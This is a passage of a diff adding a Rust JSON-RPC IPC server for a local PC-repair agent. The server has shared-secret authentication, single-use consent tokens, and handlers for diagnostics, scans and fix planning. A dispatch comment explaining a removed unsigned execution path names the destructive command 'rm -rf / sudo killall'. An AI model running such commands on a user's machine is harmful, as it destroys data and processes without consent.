@@ -1,0 +1,5543 @@
+//! JSON-RPC 2.0 IPC server over Unix domain sockets.
+//!
+//! Provides a newline-delimited JSON-RPC interface for the Tauri UI and
+//! other local consumers to communicate with the running agent.
+
+use crate::agent::{diagnostics, health};
+use crate::fix::ai_fix;
+use crate::scanner::engine::ScanEngine;
+use secrecy::{ExposeSecret, SecretString};
+use serde::{Deserialize, Serialize};
+use std::path::PathBuf;
+use std::time::Instant;
+use tokio::io::{AsyncBufReadExt, AsyncWriteExt, BufReader};
+#[cfg(unix)]
+use tokio::net::UnixListener;
+use tokio::sync::watch;
+use tracing::{debug, error, info, warn};
+
+/// Server start time, set once on first call to `run()`.
+static START_TIME: std::sync::OnceLock<Instant> = std::sync::OnceLock::new();
+
+/// IPC shared secret for authenticating local clients.
+/// Wrapped in `SecretString` to prevent accidental logging and
+/// ensure memory is zeroized on drop.
+static IPC_SECRET: std::sync::OnceLock<SecretString> = std::sync::OnceLock::new();
+
+/// Pending AI consent tokens: problem_id -> random token.
+/// Tokens are single-use and expire when consumed or on server restart.
+static AI_CONSENT_TOKENS: std::sync::LazyLock<
+  std::sync::Mutex<std::collections::HashMap<String, String>>,
+> = std::sync::LazyLock::new(|| std::sync::Mutex::new(std::collections::HashMap::new()));
+
+/// Fixed store key for the Minecraft consent token.
+///
+/// The Minecraft fix path uses a single pending-token slot (one active fix
+/// at a time). Using a stable key avoids a problem-id round-trip while still
+/// guaranteeing the expected token comes from server state, never from the
+/// caller.
+const MINECRAFT_CONSENT_KEY: &str = "__minecraft_consent__";
+
+/// Ceiling on the pre-flight instance copy taken before a Minecraft fix.
+///
+/// A vanilla instance is well under a gigabyte; a heavily modded one with many
+/// worlds can be far larger. Past this, copying costs more time and disk than
+/// the fix is worth, and `backup_tree` returns an error rather than covering
+/// part of the instance — so the fix is refused with an explanation instead of
+/// running on a rollback net that only looks complete.
+const MINECRAFT_BACKUP_MAX_BYTES: u64 = 8 * 1024 * 1024 * 1024;
+
+/// Key prefix for rollback consent tokens (pick-list #7).
+///
+/// Rollback consent is bound to the exact restore target: the store key
+/// embeds the snapshot name plus a digest of the (sorted) changed-path set,
+/// so a token minted for one snapshot/path-set can never authorize a
+/// different restore target — a mismatched target is simply a key miss.
+const ROLLBACK_CONSENT_KEY_PREFIX: &str = "__rollback_consent__";
+
+/// Reserved prefix for internally-namespaced consent-store keys.
+///
+/// `MINECRAFT_CONSENT_KEY` and `ROLLBACK_CONSENT_KEY_PREFIX` both live under
+/// this prefix. `problem_id` values passed to `request_discover_consent` are
+/// caller-controlled and used verbatim as the `AI_CONSENT_TOKENS` store key,
+/// so without this guard a caller could mint a discover-consent token with
+/// e.g. `problem_id = "__rollback_consent__::<snapshot>::<hash>"` and obtain
+/// a token stored at a valid rollback consent key — breaking kind-isolation
+/// between consent types. Verified against real `problem_id` producers
+/// (desktop UI uses `df-<rand>`; server-side diagnostics use
+/// `cpu-`/`mem-`/`disk-`/`net-`/`crash-` prefixes), none of which start with
+/// `__`, so rejecting the whole reserved namespace — not just the exact
+/// rollback prefix — is safe. Security review follow-up to commit
+/// fc422779 (rollback_fix IPC gating).
+const RESERVED_CONSENT_KEY_PREFIX: &str = "__";
+
+/// Compute the consent-store key binding a rollback consent token to its
+/// exact target (snapshot name + path set). Paths are sorted so ordering
+/// differences between mint and use don't break the binding.
+fn rollback_consent_key(snapshot_name: &str, changed_paths: &[String]) -> String {
+  use sha2::{Digest, Sha256};
+  let mut sorted: Vec<&str> = changed_paths.iter().map(String::as_str).collect();
+  sorted.sort_unstable();
+  let mut hasher = Sha256::new();
+  for p in sorted {
+    hasher.update(p.as_bytes());
+    hasher.update([0u8]);
+  }
+  format!(
+    "{ROLLBACK_CONSENT_KEY_PREFIX}::{snapshot_name}::{:x}",
+    hasher.finalize()
+  )
+}
+
+/// Generate a cryptographically random consent token: hex-encoded 32-byte
+/// OS-CSPRNG output (64 hex chars), on all platforms.
+fn generate_consent_token() -> String {
+  use rand::RngCore;
+  let mut buf = [0u8; 32];
+  rand::rngs::OsRng.fill_bytes(&mut buf);
+  buf.iter().map(|b| format!("{b:02x}")).collect()
+}
+
+// ---------------------------------------------------------------------------
+// JSON-RPC types
+// ---------------------------------------------------------------------------
+
+#[derive(Debug, Deserialize)]
+struct JsonRpcRequest {
+  jsonrpc: String,
+  method: String,
+  #[serde(default)]
+  params: Option<serde_json::Value>,
+  id: serde_json::Value,
+}
+
+#[derive(Debug, Serialize)]
+pub struct JsonRpcResponse {
+  jsonrpc: &'static str,
+  #[serde(skip_serializing_if = "Option::is_none")]
+  result: Option<serde_json::Value>,
+  #[serde(skip_serializing_if = "Option::is_none")]
+  error: Option<JsonRpcError>,
+  id: serde_json::Value,
+}
+
+#[derive(Debug, Serialize)]
+struct JsonRpcError {
+  code: i32,
+  message: String,
+}
+
+impl JsonRpcResponse {
+  fn success(id: serde_json::Value, result: serde_json::Value) -> Self {
+    Self {
+      jsonrpc: "2.0",
+      result: Some(result),
+      error: None,
+      id,
+    }
+  }
+
+  fn error(id: serde_json::Value, code: i32, message: impl Into<String>) -> Self {
+    Self {
+      jsonrpc: "2.0",
+      result: None,
+      error: Some(JsonRpcError {
+        code,
+        message: message.into(),
+      }),
+      id,
+    }
+  }
+
+  /// The success `result` payload, if this response is a success.
+  /// Exposed for tests that assert on the IPC response shape.
+  pub fn result_value(&self) -> Option<&serde_json::Value> {
+    self.result.as_ref()
+  }
+
+  /// Whether this response carries a JSON-RPC error.
+  pub fn is_error(&self) -> bool {
+    self.error.is_some()
+  }
+
+  /// The JSON-RPC error code, if this response is an error.
+  pub fn error_code(&self) -> Option<i32> {
+    self.error.as_ref().map(|e| e.code)
+  }
+}
+
+// ---------------------------------------------------------------------------
+// Standard JSON-RPC error codes
+// ---------------------------------------------------------------------------
+
+const METHOD_NOT_FOUND: i32 = -32601;
+const INVALID_PARAMS: i32 = -32602;
+const PARSE_ERROR: i32 = -32700;
+const INVALID_REQUEST: i32 = -32600;
+const UNAUTHORIZED: i32 = -32001;
+
+/// Generate a 32-byte hex-encoded shared secret for IPC authentication.
+fn generate_ipc_secret() -> String {
+  generate_consent_token() // reuses the same CSPRNG-based hex generator
+}
+
+/// Write the IPC shared secret to a file with 0o600 permissions.
+/// The desktop app reads this file to authenticate its IPC requests.
+fn write_secret_file(
+  socket_path: &std::path::Path,
+  secret: &str,
+) -> Result<(), Box<dyn std::error::Error + Send + Sync>> {
+  let secret_path = ipc_secret_path(socket_path);
+  if let Some(parent) = secret_path.parent() {
+    std::fs::create_dir_all(parent)?;
+  }
+  std::fs::write(&secret_path, secret.as_bytes())?;
+  #[cfg(unix)]
+  {
+    use std::os::unix::fs::PermissionsExt;
+    std::fs::set_permissions(&secret_path, std::fs::Permissions::from_mode(0o600))?;
+  }
+  info!(path = %secret_path.display(), "IPC secret written");
+  Ok(())
+}
+
+/// Derive the secret file path from the socket path.
+/// e.g. ~/.justfixit/agent.sock -> ~/.justfixit/agent.secret
+pub fn ipc_secret_path(socket_path: &std::path::Path) -> PathBuf {
+  socket_path.with_extension("secret")
+}
+
+/// Derive the Windows named-pipe name from the socket path so the agent server
+/// and the desktop client agree on the endpoint without extra plumbing.
+/// e.g. ...\agent.sock -> \\.\pipe\justfixit-agent
+#[cfg(windows)]
+pub fn pipe_name(socket_path: &std::path::Path) -> String {
+  let stem = socket_path
+    .file_stem()
+    .and_then(|s| s.to_str())
+    .unwrap_or("agent");
+  format!(r"\\.\pipe\justfixit-{stem}")
+}
+
+/// Validate the IPC auth token from a JSON-RPC request.
+/// Returns true if authentication passes.
+fn validate_ipc_auth(params: Option<&serde_json::Value>) -> bool {
+  let Some(secret) = IPC_SECRET.get() else {
+    // Deny by default when secret not yet initialized (startup race)
+    warn!("IPC auth denied: shared secret not yet initialized");
+    return false;
+  };
+
+  let Some(params) = params else {
+    return false;
+  };
+
+  let Some(token) = params.get("__ipc_secret").and_then(|v| v.as_str()) else {
+    return false;
+  };
+
+  let secret_bytes = secret.expose_secret().as_bytes();
+
+  // Constant-time comparison via `subtle` crate to prevent timing attacks.
+  // ConstantTimeEq handles length mismatch safely (returns 0 on different lengths).
+  use subtle::ConstantTimeEq;
+  token.as_bytes().ct_eq(secret_bytes).into()
+}
+
+// ---------------------------------------------------------------------------
+// Server entry point
+// ---------------------------------------------------------------------------
+
+/// Start the IPC server, listening on the given Unix socket path.
+///
+/// Runs until the `shutdown` watch channel receives `true`.
+pub async fn run(
+  socket_path: PathBuf,
+  mut shutdown: watch::Receiver<bool>,
+) -> Result<(), Box<dyn std::error::Error + Send + Sync>> {
+  // Generate and store the IPC shared secret for client authentication.
+  // The shared secret (validated in constant time on every request) is the
+  // primary auth gate on all platforms; the OS-level restriction (0o600 on
+  // Unix, the named pipe's default local-only ACL on Windows) is defense in
+  // depth, not the sole control.
+  let secret = generate_ipc_secret();
+  write_secret_file(&socket_path, &secret)?;
+  IPC_SECRET.get_or_init(|| SecretString::from(secret));
+  START_TIME.get_or_init(Instant::now);
+
+  #[cfg(unix)]
+  {
+    // Remove stale socket file if it exists
+    if socket_path.exists() {
+      std::fs::remove_file(&socket_path)?;
+    }
+
+    let listener = UnixListener::bind(&socket_path)?;
+
+    // Restrict socket permissions to owner-only (0o600) to prevent
+    // other local processes from connecting and issuing commands.
+    {
+      use std::os::unix::fs::PermissionsExt;
+      let perms = std::fs::Permissions::from_mode(0o600);
+      if let Err(e) = std::fs::set_permissions(&socket_path, perms) {
+        warn!(error = %e, "failed to set socket permissions to 0o600");
+      }
+    }
+
+    info!(path = %socket_path.display(), "IPC server listening (unix socket, auth enabled)");
+
+    loop {
+      tokio::select! {
+          result = listener.accept() => {
+              match result {
+                  Ok((stream, _addr)) => {
+                      debug!("IPC client connected");
+                      tokio::spawn(handle_connection(stream));
+                  }
+                  Err(e) => {
+                      error!(error = %e, "failed to accept IPC connection");
+                  }
+              }
+          }
+          _ = shutdown.changed() => {
+              if *shutdown.borrow() {
+                  info!("IPC server shutting down");
+                  break;
+              }
+          }
+      }
+    }
+
+    // Clean up the socket file (Unix only).
+    let _ = std::fs::remove_file(&socket_path);
+  }
+
+  #[cfg(windows)]
+  {
+    use tokio::net::windows::named_pipe::ServerOptions;
+    let name = pipe_name(&socket_path);
+
+    // Create the first pipe instance, then a fresh instance per accepted
+    // client (the standard tokio named-pipe server accept loop).
+    let mut server = ServerOptions::new()
+      .first_pipe_instance(true)
+      .create(&name)?;
+    info!(pipe = %name, "IPC server listening (named pipe, auth enabled)");
+
+    loop {
+      tokio::select! {
+          result = server.connect() => {
+              match result {
+                  Ok(()) => {
+                      debug!("IPC client connected");
+                      // Hand the connected instance to the handler and create a
+                      // fresh instance to accept the next client.
+                      let connected = server;
+                      server = ServerOptions::new().create(&name)?;
+                      tokio::spawn(handle_connection(connected));
+                  }
+                  Err(e) => {
+                      error!(error = %e, "failed to accept IPC connection");
+                      // Recreate the instance to avoid a tight error loop.
+                      server = ServerOptions::new().create(&name)?;
+                  }
+              }
+          }
+          _ = shutdown.changed() => {
+              if *shutdown.borrow() {
+                  info!("IPC server shutting down");
+                  break;
+              }
+          }
+      }
+    }
+  }
+
+  // Clean up the secret file (a real file on every platform).
+  let _ = std::fs::remove_file(ipc_secret_path(&socket_path));
+  Ok(())
+}
+
+// ---------------------------------------------------------------------------
+// Connection handler
+// ---------------------------------------------------------------------------
+
+async fn handle_connection<S>(stream: S)
+where
+  S: tokio::io::AsyncRead + tokio::io::AsyncWrite + Send + Unpin + 'static,
+{
+  let (reader, mut writer) = tokio::io::split(stream);
+  let mut reader = BufReader::new(reader);
+  let mut line = String::new();
+
+  loop {
+    line.clear();
+    match reader.read_line(&mut line).await {
+      Ok(0) => {
+        debug!("IPC client disconnected");
+        break;
+      }
+      Ok(_) => {
+        let response = process_message(line.trim()).await;
+        let mut out = match serde_json::to_string(&response) {
+          Ok(s) => s,
+          Err(e) => {
+            error!(error = %e, "failed to serialize response");
+            break;
+          }
+        };
+        out.push('\n');
+        if let Err(e) = writer.write_all(out.as_bytes()).await {
+          warn!(error = %e, "failed to write IPC response");
+          break;
+        }
+      }
+      Err(e) => {
+        warn!(error = %e, "IPC read error");
+        break;
+      }
+    }
+  }
+}
+
+async fn process_message(raw: &str) -> JsonRpcResponse {
+  let req: JsonRpcRequest = match serde_json::from_str(raw) {
+    Ok(r) => r,
+    Err(_) => {
+      return JsonRpcResponse::error(serde_json::Value::Null, PARSE_ERROR, "parse error");
+    }
+  };
+
+  if req.jsonrpc != "2.0" {
+    return JsonRpcResponse::error(req.id, INVALID_REQUEST, "invalid JSON-RPC version");
+  }
+
+  // Validate IPC shared secret on every request
+  if !validate_ipc_auth(req.params.as_ref()) {
+    warn!(method = %req.method, "IPC request rejected: invalid or missing auth token");
+    return JsonRpcResponse::error(
+      req.id,
+      UNAUTHORIZED,
+      "unauthorized: invalid or missing IPC secret",
+    );
+  }
+
+  dispatch(&req.method, req.params.as_ref(), req.id).await
+}
+
+// ---------------------------------------------------------------------------
+// Method dispatch
+// ---------------------------------------------------------------------------
+
+async fn dispatch(
+  method: &str,
+  params: Option<&serde_json::Value>,
+  id: serde_json::Value,
+) -> JsonRpcResponse {
+  match method {
+    "health" => handle_health(id).await,
+    "diagnose" => handle_diagnose(id).await,
+    "scan" => handle_scan(params, id).await,
+    // FIX-H / SEC-CRIT-2: the legacy unsigned `execute_fix` RCE path was
+    // removed (ran rm -rf / sudo killall with no signature gate and only a
+    // presence-check on the consent token). Old desktop clients that still
+    // send it get a clear deprecation error; all real fixes now route through
+    // the gated `approve_and_execute_fix` (AI) or `minecraft_apply_fix` paths,
+    // both of which run through the signed, whitelisted, argv executor.
+    "execute_fix" => JsonRpcResponse::error(
+      id,
+      INVALID_REQUEST,
+      "execute_fix was removed (unsigned execution path). \
+       Use propose_fix + approve_and_execute_fix instead.",
+    ),
+    "propose_fix" => handle_propose_fix(params, id).await,
+    "approve_and_execute_fix" => handle_approve_and_execute_fix(params, id).await,
+    // AGNT-03 hookup: the generic, package-agnostic certified-fix flow
+    // (route -> cache -> load_verified -> execute_package_gated). Reuses the
+    // same consent + kill-switch + signature gating as the AI path; no ungated
+    // path is introduced at the IPC boundary.
+    "request_discover_consent" => handle_request_discover_consent(params, id),
+    "discover_and_fix" => handle_discover_and_fix(params, id).await,
+    "knowledge_status" => handle_knowledge_status(id).await,
+    "get_history" => handle_get_history(id),
+    "get_settings" => handle_get_settings(id),
+    // Steam: both are READ-ONLY. Scanning and diagnosing change nothing, so
+    // they carry no consent gate — the gate belongs on the fix that follows.
+    "steam_scan" => handle_steam_scan(params, id),
+    "steam_diagnose" => handle_steam_diagnose(params, id),
+    // Launching a game takes over the screen, so this is only ever done
+    // when explicitly asked — never appended silently to a fix.
+    "steam_verify_launch" => handle_steam_verify_launch(params, id).await,
+    // Instance detection walks launcher directories; keep it off the async
+    // workers so one slow disk can't stall every other connection.
+    "minecraft_detect_instances" => {
+      let fallback_id = id.clone();
+      tokio::task::spawn_blocking(move || handle_minecraft_detect_instances(id))
+        .await
+        .unwrap_or_else(|e| {
+          JsonRpcResponse::error(
+            fallback_id,
+            INTERNAL_ERROR,
+            format!("minecraft instance detection failed: {e}"),
+          )
+        })
+    }
+    "minecraft_scan_issues" => handle_minecraft_scan_issues(params, id).await,
+    // SEC-CRIT-1: request_minecraft_consent mints a CSPRNG token server-side and
+    // stores it in AI_CONSENT_TOKENS. minecraft_apply_fix then looks up + consumes
+    // that stored token, so expected always comes from server state, never from
+    // the caller. This replaces the previous token(t.clone(), t.clone()) no-op.
+    "request_minecraft_consent" => handle_request_minecraft_consent(id),
+    "minecraft_apply_fix" => handle_minecraft_apply_fix(params, id).await,
+    "get_model_status" => handle_get_model_status(id).await,
+    "download_model" => handle_download_model(id).await,
+    // Pick-list #7: rollback is a system-mutating path (bulk file restore) and
+    // is gated exactly like the other mutating IPC methods — a server-minted,
+    // single-use, target-bound consent token + the on-disk kill switch.
+    // request_rollback_consent mints the token; rollback_fix consumes it.
+    "request_rollback_consent" => handle_request_rollback_consent(params, id),
+    "rollback_fix" => handle_rollback_fix(params, id).await,
+    _ => JsonRpcResponse::error(
+      id,
+      METHOD_NOT_FOUND,
+      format!("method not found: {}", method),
+    ),
+  }
+}
+
+/// Test-only entry to the method dispatch `match` (bypasses the socket + auth
+/// layer). Used to prove a method name is registered (not `METHOD_NOT_FOUND`).
+pub async fn dispatch_for_test(
+  method: &str,
+  params: Option<&serde_json::Value>,
+  id: serde_json::Value,
+) -> JsonRpcResponse {
+  dispatch(method, params, id).await
+}
+
+// ---------------------------------------------------------------------------
+// Method handlers
+// ---------------------------------------------------------------------------
+
+/// Internal error code for collection failures.
+const INTERNAL_ERROR: i32 = -32603;
+
+async fn handle_health(id: serde_json::Value) -> JsonRpcResponse {
+  let system_state = match diagnostics::shared_system_state().await {
+    Ok(s) => s,
+    Err(e) => {
+      warn!(error = %e, "health: failed to collect system state");
+      return JsonRpcResponse::error(id, INTERNAL_ERROR, format!("diagnostics failed: {e}"));
+    }
+  };
+
+  let score = health::compute_health_score(&system_state);
+  let value = score.value();
+  let status = match value {
+    80..=100 => "healthy",
+    60..=79 => "fair",
+    40..=59 => "needs_attention",
+    _ => "critical",
+  };
+
+  let uptime_seconds = START_TIME.get().map(|t| t.elapsed().as_secs()).unwrap_or(0);
+
+  let avg_disk: f32 = if system_state.disks.is_empty() {
+    0.0
+  } else {
+    system_state
+      .disks
+      .iter()
+      .map(|d| d.usage_percent)
+      .sum::<f32>()
+      / system_state.disks.len() as f32
+  };
+
+  debug!(score = value, status, uptime_seconds, "health response");
+
+  JsonRpcResponse::success(
+    id,
+    serde_json::json!({
+        "score": value,
+        "status": status,
+        "uptime_seconds": uptime_seconds,
+        "cpu_percent": system_state.cpu.usage_percent,
+        "memory_percent": system_state.memory.usage_percent,
+        "disk_percent": avg_disk
+    }),
+  )
+}
+
+async fn handle_diagnose(id: serde_json::Value) -> JsonRpcResponse {
+  let system_state = match diagnostics::collect_system_state().await {
+    Ok(s) => s,
+    Err(e) => {
+      warn!(error = %e, "diagnose: failed to collect system state");
+      return JsonRpcResponse::error(id, INTERNAL_ERROR, format!("diagnostics failed: {e}"));
+    }
+  };
+
+  let score = health::compute_health_score(&system_state);
+  let diagnostic_id = uuid::Uuid::new_v4().to_string();
+  let mut problems = Vec::new();
+  let mut consent_tokens = serde_json::Map::new();
+
+  if system_state.cpu.usage_percent > 80.0 {
+    let problem_id = format!("cpu-{}", &diagnostic_id[..8]);
+    consent_tokens.insert(
+      problem_id.clone(),
+      serde_json::Value::String(generate_consent_token()),
+    );
+    problems.push(serde_json::json!({
+        "id": problem_id,
+        "title": "High CPU usage",
+        "description": format!(
+            "CPU usage is at {:.1}%, which may slow down your computer.",
+            system_state.cpu.usage_percent
+        ),
+        "severity": if system_state.cpu.usage_percent > 95.0 { "critical" } else { "warning" },
+        "confidence": 0.9,
+        "category": "performance"
+    }));
+  }
+
+  if system_state.memory.usage_percent > 80.0 {
+    let problem_id = format!("mem-{}", &diagnostic_id[..8]);
+    consent_tokens.insert(
+      problem_id.clone(),
+      serde_json::Value::String(generate_consent_token()),
+    );
+    problems.push(serde_json::json!({
+        "id": problem_id,
+        "title": "High memory usage",
+        "description": format!(
+            "Memory usage is at {:.1}%. Applications may become unresponsive.",
+            system_state.memory.usage_percent
+        ),
+        "severity": if system_state.memory.usage_percent > 95.0 { "critical" } else { "warning" },
+        "confidence": 0.9,
+        "category": "performance"
+    }));
+  }
+
+  for disk in &system_state.disks {
+    if disk.usage_percent > 90.0 {
+      let problem_id = format!("disk-{}", &diagnostic_id[..8]);
+      consent_tokens.insert(
+        problem_id.clone(),
+        serde_json::Value::String(generate_consent_token()),
+      );
+      let available_gb = disk.available_bytes as f64 / 1_073_741_824.0;
+      problems.push(serde_json::json!({
+          "id": problem_id,
+          "title": format!("Low disk space on {}", disk.mount_point),
+          "description": format!(
+              "Disk '{}' is {:.1}% full with only {:.1} GB remaining.",
+              disk.mount_point, disk.usage_percent, available_gb
+          ),
+          "severity": if disk.usage_percent > 95.0 { "critical" } else { "warning" },
+          "confidence": 0.95,
+          "category": "storage"
+      }));
+      break; // one disk problem per diagnostic
+    }
+  }
+
+  let any_up = system_state.network.iter().any(|n| n.is_up);
+  if !any_up && !system_state.network.is_empty() {
+    let problem_id = format!("net-{}", &diagnostic_id[..8]);
+    consent_tokens.insert(
+      problem_id.clone(),
+      serde_json::Value::String(generate_consent_token()),
+    );
+    problems.push(serde_json::json!({
+        "id": problem_id,
+        "title": "No network connectivity",
+        "description": "No active network interfaces detected. Internet access may be unavailable.",
+        "severity": "critical",
+        "confidence": 0.85,
+        "category": "network"
+    }));
+  }
+
+  // --- Mac-specific scans (run in parallel for speed) ---
+  let diag_id = diagnostic_id.clone();
+  let mac_scans = tokio::task::spawn_blocking(move || run_mac_scans(&diag_id));
+  if let Ok(mac_results) = mac_scans.await {
+    for (problem, token) in mac_results {
+      if let Some(pid) = problem.get("id").and_then(|v| v.as_str()) {
+        consent_tokens.insert(pid.to_string(), serde_json::Value::String(token));
+      }
+      problems.push(problem);
+    }
+  }
+
+  // Store consent tokens in the global map so execute_fix can validate them
+  if let Ok(mut map) = AI_CONSENT_TOKENS.lock() {
+    for (pid, token_val) in &consent_tokens {
+      if let Some(token_str) = token_val.as_str() {
+        map.insert(pid.clone(), token_str.to_string());
+      }
+    }
+  }
+
+  debug!(
+      diagnostic_id = %diagnostic_id,
+      score = score.value(),
+      problem_count = problems.len(),
+      "diagnose response"
+  );
+
+  JsonRpcResponse::success(
+    id,
+    serde_json::json!({
+        "diagnostic_id": diagnostic_id,
+        "problems": problems,
+        "consent_tokens": consent_tokens
+    }),
+  )
+}
+
+/// Native scan — checks for real broken things.
+/// Params: { "category": "crashes" | "browser" | "malware" | ... | null (= all) }
+async fn handle_scan(params: Option<&serde_json::Value>, id: serde_json::Value) -> JsonRpcResponse {
+  let category = params
+    .and_then(|p| p.get("category"))
+    .and_then(|v| v.as_str())
+    .map(|s| crate::scanner::ScanCategory::from_str(s));
+
+  let scan_result =
+    tokio::task::spawn_blocking(move || crate::scanner::engine::ScanEngine::scan(category)).await;
+
+  match scan_result {
+    Ok(result) => {
+      let mut consent_tokens = serde_json::Map::new();
+      for issue in &result.issues {
+        consent_tokens.insert(
+          issue.id.clone(),
+          serde_json::Value::String(generate_consent_token()),
+        );
+      }
+
+      // Store consent tokens in the global map so execute_fix can validate them
+      if let Ok(mut map) = AI_CONSENT_TOKENS.lock() {
+        for (pid, token_val) in &consent_tokens {
+          if let Some(token_str) = token_val.as_str() {
+            map.insert(pid.clone(), token_str.to_string());
+          }
+        }
+      }
+
+      JsonRpcResponse::success(
+        id,
+        serde_json::json!({
+            "diagnostic_id": result.diagnostic_id,
+            "scan_type": "native",
+            "issues_found": result.issues_found,
+            "scan_duration_ms": result.scan_duration_ms,
+            "checks_run": result.checks_run,
+            "problems": result.issues,
+            "consent_tokens": consent_tokens,
+        }),
+      )
+    }
+    Err(e) => JsonRpcResponse::error(id, INTERNAL_ERROR, format!("scan failed: {e}")),
+  }
+}
+
+// ---------------------------------------------------------------------------
+// Fix It: propose_fix / approve_and_execute_fix
+// ---------------------------------------------------------------------------
+
+/// JSON-RPC error code: the problem has no safe, tested fix. Nothing ran.
+const NOT_ACTIONABLE: i32 = -32010;
+
+const NO_FIX_REASON: &str = "We don't have a safe, tested fix for this yet. Nothing was changed.";
+const REJECTED_PACKAGE_REASON: &str = "The fix for this problem didn't pass our safety check, so we didn't offer it. Nothing was changed.";
+const PENDING_NOTE: &str = "This problem is measured over the last hour of system activity, so we'll check it again on the next scan.";
+const STILL_DETECTED_NOTE: &str = "The problem was still detected after the fix.";
+const RESOLVED_NOTE: &str = "A new scan no longer finds this problem.";
+
+/// The problem a Fix It request is about, as the UI forwards it from the scan.
+///
+/// Params: `problem_id` (required), `title`, `description`, `category`,
+/// `evidence` (string[]), `fix_package_id` (string|null). Missing fields keep
+/// their pre-0.1.5 defaults so an older shell still gets an answer.
+#[derive(Debug, Clone)]
+pub struct ProblemParams {
+  pub problem_id: String,
+  pub title: String,
+  pub description: String,
+  pub category: String,
+  pub evidence: Vec<String>,
+  pub fix_package_id: Option<String>,
+}
+
+impl ProblemParams {
+  pub fn from_params(params: Option<&serde_json::Value>) -> Option<Self> {
+    let text = |key: &str| {
+      params
+        .and_then(|p| p.get(key))
+        .and_then(|v| v.as_str())
+        .map(String::from)
+    };
+    let problem_id = text("problem_id")?;
+    let title = text("title").unwrap_or_else(|| "Unknown issue".to_string());
+    let description = text("description").unwrap_or_default();
+    let evidence = params
+      .and_then(|p| p.get("evidence"))
+      .and_then(|v| v.as_array())
+      .map(|arr| {
+        arr
+          .iter()
+          .filter_map(|v| v.as_str().map(String::from))
+          .collect()
+      })
+      .unwrap_or_else(|| {
+        if description.is_empty() {
+          vec![title.clone()]
+        } else {
+          vec![description.clone()]
+        }
+      });
+    Some(Self {
+      problem_id,
+      category: text("category").unwrap_or_else(|| "other".to_string()),
+      fix_package_id: text("fix_package_id").filter(|id| !id.trim().is_empty()),
+      title,
+      description,
+      evidence,
+    })
+  }
+
+  fn issue(&self) -> crate::scanner::engine::Issue {
+    crate::scanner::engine::Issue {
+      id: self.problem_id.clone(),
+      title: self.title.clone(),
+      description: self.description.clone(),
+      severity: 1,
+      category: self.category.clone(),
+      fix_package_id: self.fix_package_id.clone(),
+      evidence: self.evidence.clone(),
+    }
+  }
+}
+
+/// What Fix It will do for a problem.
+#[derive(Debug, Clone)]
+pub enum FixPlan {
+  /// A certified package from the local cache; executed via the package path.
+  Package {
+    fix_package_id: String,
+    proposal: ai_fix::ProposedFix,
+  },
+  /// Steps proposed after a language model answered.
+  Ai(ai_fix::ProposedFix),
+  /// The built-in Minecraft repair (signed embedded/catalog packages run by
+  /// the native engine, instance backed up first). Local only: needs no
+  /// model, no cloud and no sign-in.
+  Minecraft {
+    instance_path: String,
+    proposal: ai_fix::ProposedFix,
+  },
+  /// No safe, tested fix. Nothing may be executed.
+  NotActionable { reason: String },
+}
+
+/// Everything the Fix It path depends on, so tests can supply their own.
+pub struct FixContext<'a> {
+  pub router: &'a crate::routing::DiagnosticRouter,
+  pub cache: Option<&'a crate::cache::PackageCache>,
+  /// Trusted Ed25519 public key (64-char hex) for catalog packages.
+  pub trusted_key_hex: Option<&'a str>,
+  /// Agent data dir holding the kill switch (`~/.justfixit`).
+  pub base_dir: Option<&'a std::path::Path>,
+  pub dry_run: bool,
+  /// Issue ids a post-fix rescan of the given category finds. `None` runs
+  /// the real scan engine.
+  pub rescan: Option<&'a (dyn Fn(&str) -> Vec<String> + Sync)>,
+  /// Finds a Minecraft instance for a Minecraft problem whose evidence names
+  /// none. `None` turns the built-in Minecraft repair off (tests that don't
+  /// exercise it).
+  pub minecraft_instance: Option<&'a (dyn Fn() -> Option<String> + Sync)>,
+}
+
+/// Fix plans the user was shown, so approval executes exactly that plan.
+static PENDING_FIX_PLANS: std::sync::LazyLock<
+  std::sync::Mutex<std::collections::HashMap<String, FixPlan>>,
+> = std::sync::LazyLock::new(|| std::sync::Mutex::new(std::collections::HashMap::new()));
+
+/// Decide what Fix It can do. Order: the problem's own certified package (if
+/// cached and verified), else — for a Minecraft problem — the built-in
+/// Minecraft repair when the instance has issues it can fix, else the AI path
+/// when a real model answers, else nothing. There is no keyword/catch-all
+/// fallback.
+///
+/// The Minecraft step comes before the AI path because it is deterministic
+/// and local: a signed-out machine with no usable model (local LLM timing out,
+/// cloud skipped without credentials — Windows GUI QA #2914063044/#2914537647)
+/// still gets Fix It, and nobody waits 60 s for a model first.
+pub async fn resolve_fix_plan(problem: &ProblemParams, ctx: &FixContext<'_>) -> FixPlan {
+  use crate::agent::fix_flow::{self, FixFlowError};
+
+  if let (Some(fix_package_id), Some(cache)) = (&problem.fix_package_id, ctx.cache) {
+    match fix_flow::load_cached_package(cache, fix_package_id, ctx.trusted_key_hex.unwrap_or("")) {
+      Ok(package) => {
+        info!(problem_id = %problem.problem_id, jfx_package = %fix_package_id, "fix plan: certified package from cache");
+        return FixPlan::Package {
+          fix_package_id: fix_package_id.clone(),
+          proposal: ai_fix::proposal_from_package(&problem.problem_id, fix_package_id, &package),
+        };
+      }
+      Err(e @ (FixFlowError::SignatureRejected { .. } | FixFlowError::NoTrustedKey)) => {
+        warn!(problem_id = %problem.problem_id, jfx_package = %fix_package_id, error = %e, "fix package rejected at trust boundary");
+        return FixPlan::NotActionable {
+          reason: REJECTED_PACKAGE_REASON.to_string(),
+        };
+      }
+      Err(e) => {
+        info!(problem_id = %problem.problem_id, jfx_package = %fix_package_id, error = %e, "fix package not usable from cache — treating as no package");
+      }
+    }
+  }
+
+  if let Some(plan) = minecraft_fix_plan(problem, ctx).await {
+    return plan;
+  }
+
+  let generator = crate::jfx::generator::JfxGenerator::new(Default::default());
+  let tier = crate::hardware::detect_profile().tier;
+  match ai_fix::propose_ai_fix(&problem.issue(), ctx.router, &generator, tier).await {
+    Ok(proposal) => FixPlan::Ai(proposal),
+    Err(e) => {
+      info!(problem_id = %problem.problem_id, reason = %e, "fix plan: no safe fix — nothing proposed");
+      FixPlan::NotActionable {
+        reason: NO_FIX_REASON.to_string(),
+      }
+    }
+  }
+}
+
+/// A problem the built-in Minecraft repair is for: the Minecraft category,
+/// Minecraft's own scan ids, or the app-log scanner's Minecraft entries
+/// (`applog-minecraft-fatal` / `-errors`).
+pub fn is_minecraft_problem(problem: &ProblemParams) -> bool {
+  problem.category.eq_ignore_ascii_case("minecraft")
+    || problem.problem_id.starts_with("minecraft-")
+    || problem.problem_id.starts_with("applog-minecraft-")
+}
+
+/// The instance a Minecraft problem's evidence points at: the parent of the
+/// `logs` / `crash-reports` directory holding the log, when that parent looks
